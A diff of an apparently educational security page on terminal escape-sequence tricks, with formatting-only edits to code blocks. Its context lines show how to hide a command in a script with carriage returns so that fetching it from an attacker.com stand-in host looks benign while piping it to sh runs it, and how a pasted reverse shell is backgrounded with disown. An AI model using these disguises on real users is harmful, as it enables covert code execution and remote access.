@@ -28,12 +28,12 @@ echo 2
 If we store it in a file, we can hide the `id` command by replacing the newline with a carriage return
 
 ```shell-session
-$ sed -i -z 's/#\n/#\r/g' script.sh
+sed -i -z 's/#\n/#\r/g' script.sh
 ```
 
 If we now host and request this URL, it will look benign, but when executing it the `id` fires:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ curl https://attacker.com/script.sh  # Looks safe
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ curl https://attacker.com/script.sh  # Looks safe
 </strong>echo 1
 echo 2
 <strong>$ curl -s localhost:8000/script.sh | sh  # Payload triggers
@@ -56,7 +56,7 @@ These are two escape sequences that can be combined to reverse the cursor back t
 
 In practice, you'll want to run the reverse shell in the background of course, and quickly so there is a minimal delay from triggering the payload. This can easily be accomplished by using `&` and `disown` to remove it from the list of background jobs. The server will host a larger payload as we try to keep the pasted text to a minimum:
 
-<pre class="language-bash" data-title="Payload"><code class="lang-bash">echo some very long command nobody would want to type out
+<pre class="language-bash" data-title="Payload"><code class="lang-shellscript">echo some very long command nobody would want to type out
 echo im sure nothing will happen if I just manually copy it
 
 
@@ -124,7 +124,7 @@ To use these color codes in any program or script, you just have to print the ri
 
 {% code title="Bash" %}
 ```shell-session
-$ echo -e '\x1b[31mRed\x1b[0m'
+echo -e '\x1b[31mRed\x1b[0m'
 ```
 {% endcode %}
 
@@ -171,5 +171,5 @@ alias discord='sed '"'"'s/\x1b\[9\([0-7]\)m/\x1b\[3\1m/g'"'"' | sed '"'"'s/\x1b\
 _Tip: use `clip.exe` on WSL_. Then you can pipe anything with colored output to `| discord`:
 
 ```shell-session
-$ ll --color=always | discord
+ll --color=always | discord
 ```
